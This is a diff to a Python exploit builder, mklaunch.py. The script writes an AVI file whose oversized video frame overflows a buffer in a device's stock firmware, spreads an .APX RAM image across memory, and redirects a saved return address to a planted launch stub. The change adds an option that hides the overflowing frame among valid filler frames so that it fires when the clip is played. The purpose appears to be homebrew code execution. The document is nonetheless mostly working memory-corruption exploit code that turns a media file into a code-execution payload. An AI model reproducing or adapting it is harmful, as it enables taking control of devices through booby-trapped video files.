@@ -1,7 +1,10 @@
 #!/usr/bin/env python3
 """Build an AVI that launches a full .APX image via the stock-firmware video-frame overflow.
 
-    python3 mklaunch.py OUT.avi APX [--clean-sp] [--no-timer-retry]
+    python3 mklaunch.py OUT.avi APX [--clean-sp] [--no-timer-retry] [--on-play]
+
+--on-play puts the launch on a later frame so it fires when the clip is PLAYED, not when the Play
+Back page opens (which only previews frame 0); valid filler frames surround it.  See mkcodelaunch.py.
 
 Instead of inserting a tiny bit of code, this lays the whole RAM image of an .APX into the AVI
 frame so the overflow deposits it across RAM, then jumps to its entry.  Reuses the self-addressing
@@ -95,7 +98,8 @@ def launch_stub(entry, clean_sp=False, mask_ints=True, fix_timer=True, timer_ret
     return s.bytes()
 
 
-def launch_frame(apx_path, clean_sp=False, timer_retry=True):
+def launch_frame(apx_path, clean_sp=False, timer_retry=True, return_slot=None):
+    slot = RETURN_SLOT if return_slot is None else return_slot
     _build, entry, ranges = ramlaunch.load_apx(Path(apx_path))
 
     # 1. cookie fill of [PAYLOAD_AT, RAM_END): word at A holds A
@@ -119,14 +123,14 @@ def launch_frame(apx_path, clean_sp=False, timer_retry=True):
         words[off(CODE_ADDR) + i] = struct.unpack('<I', code[4 * i:4 * i + 4])[0]
 
     # 4. bend the redirected return to the stub
-    words[off(RETURN_SLOT)] = CODE_ADDR
+    words[off(slot)] = CODE_ADDR
 
     # sanity: stub region must not collide with any image range
     stub_lo, stub_hi = CODE_ADDR, CODE_ADDR + len(code)
     for address, contents in ranges:
         assert stub_hi <= address or address + len(contents) <= stub_lo, 'stub collides image'
     for address, contents in ranges:
-        assert not (address <= RETURN_SLOT < address + len(contents)), 'return slot inside image'
+        assert not (address <= slot < address + len(contents)), 'return slot inside image'
 
     return b''.join(struct.pack('<I', w & 0xffffffff) for w in words), entry, ranges, len(code)
 
@@ -138,10 +142,14 @@ if __name__ == '__main__':
     if len(argv) != 2:
         sys.exit(__doc__)
     out, apx = argv
-    frame, entry, ranges, codelen = launch_frame(apx, clean_sp, timer_retry)
-    Path(out).write_bytes(mkx.avi(frame))
-    print(f'wrote {out}')
-    print(f'  entry 0x{entry:08x}, stub at 0x{CODE_ADDR:08x} ({codelen} bytes)'
+    on_play = '--on-play' in sys.argv[1:]
+    slot = mkx.RETURN_SLOT_PLAY if on_play else RETURN_SLOT
+    frame, entry, ranges, codelen = launch_frame(apx, clean_sp, timer_retry, return_slot=slot)
+    # on page open the oversized blob is frame 0; on play it rides a later even frame (buffer A),
+    # with valid filler frames so the preview and the earlier frame decode cleanly.
+    Path(out).write_bytes(mkx.avi_on_play(frame) if on_play else mkx.avi(frame))
+    print(f'wrote {out}  [{"on play, frame %d" % mkx.ON_PLAY_FRAME if on_play else "on page open, frame 0"}]')
+    print(f'  entry 0x{entry:08x}, stub at 0x{CODE_ADDR:08x} ({codelen} bytes), return slot 0x{slot:08x}'
           f'{" (clean SP)" if clean_sp else ""}{" [single timer write]" if not timer_retry else " [timer retry]"}')
     for address, contents in ranges:
         print(f'  range 0x{address:08x}..0x{address + len(contents):08x} ({len(contents)} bytes)')
